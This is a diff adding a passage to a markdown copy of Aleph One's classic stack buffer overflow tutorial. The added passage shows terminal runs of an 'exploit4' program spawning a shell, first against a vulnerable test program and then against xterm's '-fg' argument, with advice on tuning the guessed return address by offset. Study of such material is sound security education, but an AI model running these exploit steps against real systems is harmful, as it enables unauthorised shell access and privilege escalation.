@@ -308,5 +308,33 @@ void main(int argc, char *argv[]) {
 }
 ```
 
+Lets try our new exploit with our vulnerable test program:
+```c
+==========================================================
+[aleph1]$ ./exploit4 768 
+Using address: 0xbffffdb0 
+[aleph1]$ ./vulnerable $RET 
+$
+
+==========================================================
+```
+Works like a charm. Now lets try it on `xterm`:
+```c
+==========================================================
+[aleph1]$ export DISPLAY=:0.0
+[aleph1]$ ./exploit4 2148
+Using address: 0xbffffdb0
+[aleph1]$ /usr/X11R6/bin/xterm -fg $RET 
+Warning: Color name
+
+...°¤ÿ¿°¤ÿ¿°¤ ...
+
+Warning: some arguments in previous message were lost 
+$
+
+==========================================================
+```
+It has certainly increased our odds. Depending on how much environment data the exploit program has compared with the program you are trying to exploit the guessed address may be too low or too high. Experiment both with positive and negative offsets.
+
 # Reference
 Smashing The Stack For Fun And Profit - Aleph One
